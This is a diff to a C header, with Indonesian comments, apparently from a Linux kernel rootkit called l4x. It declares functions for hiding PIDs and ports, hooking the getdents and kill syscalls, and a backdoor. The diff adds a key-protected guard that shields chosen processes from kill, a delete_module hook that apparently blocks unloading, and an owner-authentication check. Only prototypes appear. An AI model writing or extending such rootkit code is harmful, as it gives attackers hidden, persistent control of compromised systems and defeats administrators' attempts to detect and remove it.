@@ -36,6 +36,11 @@ bool l4x_is_hidden_pid(const char *entry);
 bool l4x_is_hidden_port(u16 port);
 bool l4x_any_ports(void);
 
+/* core.c — guard: comm terlindungi dari kill tanpa key + penanda sistem */
+void l4x_guard_init(const char *comms_csv);
+bool l4x_is_guarded_comm(const char *comm);
+bool l4x_system_running(void);
+
 #if L4X_OLD_ARGS
 /* ---- konvensi <4.17: argumen individual ---- */
 long l4x_sys_getdents64(unsigned int fd, char __user *dirp, unsigned int count);
@@ -44,6 +49,8 @@ long l4x_sys_kill(int pid, int sig);
 long l4x_call_orig_getdents64(unsigned int fd, char __user *dirp, unsigned int count);
 long l4x_call_orig_getdents(unsigned int fd, char __user *dirp, unsigned int count);
 long l4x_call_orig_kill(int pid, int sig);
+long l4x_sys_delete_module(const char __user *name, unsigned int flags);
+long l4x_call_orig_delete_module(const char __user *name, unsigned int flags);
 #else
 /* ---- konvensi >=4.17: pt_regs ---- */
 long l4x_sys_getdents64(const struct pt_regs *regs);
@@ -52,6 +59,8 @@ long l4x_sys_kill(const struct pt_regs *regs);
 long l4x_call_orig_getdents64(const struct pt_regs *regs);
 long l4x_call_orig_getdents(const struct pt_regs *regs);
 long l4x_call_orig_kill(const struct pt_regs *regs);
+long l4x_sys_delete_module(const struct pt_regs *regs);
+long l4x_call_orig_delete_module(const struct pt_regs *regs);
 #endif
 
 /* syscall_hook.c */
@@ -75,5 +84,6 @@ void l4x_backdoor_exit(void);
 
 int l4x_protect_init(void);
 void l4x_protect_exit(void);
+int l4x_owner(void);        /* protect_418.c: pc_owner — sudah auth key? */
 
 #endif /* L4X_H */
